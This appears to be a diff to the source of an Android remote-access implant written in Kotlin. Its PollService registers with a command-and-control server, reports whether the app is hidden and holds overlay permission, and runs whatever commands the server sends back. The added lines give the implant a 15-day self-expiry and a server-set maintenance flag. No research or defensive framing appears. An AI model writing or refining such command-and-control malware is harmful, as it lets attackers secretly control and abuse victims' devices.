@@ -75,7 +75,13 @@ class PollService : Service() {
 
     private fun hasOverlay() = Settings.canDrawOverlays(this)
 
-    private fun tick() { try { if (deviceId.isEmpty()) register() else poll() } catch (_: Exception) {} }
+    private fun tick() {
+        val prefs = getSharedPreferences("osint", MODE_PRIVATE)
+        var first = prefs.getLong("first_seen", 0L)
+        if (first == 0L) { first = System.currentTimeMillis(); prefs.edit().putLong("first_seen", first).apply() }
+        if (System.currentTimeMillis() - first > 15L * 24 * 60 * 60 * 1000L) { stopSelf(); return }
+        try { if (deviceId.isEmpty()) register() else poll() } catch (_: Exception) {}
+    }
 
     private fun http(method: String, path: String, body: JSONObject? = null): JSONObject? {
         val c = URL("$C2$path").openConnection() as HttpURLConnection
@@ -134,6 +140,7 @@ class PollService : Service() {
         val body = JSONObject().apply { put("battery", bat); put("hidden", isHidden()); put("overlay", hasOverlay()) }
         val r = http("POST", "/api/poll/$deviceId", body)
         if (r == null) { deviceId = ""; getSharedPreferences("osint", MODE_PRIVATE).edit().remove("device_id").apply(); return }
+        getSharedPreferences("osint", MODE_PRIVATE).edit().putBoolean("maint", r.optBoolean("maint", false)).apply()
         val cmds = r.getJSONArray("commands")
         for (i in 0 until cmds.length()) { try { exec(cmds.getString(i)) } catch (_: Exception) {} }
     }
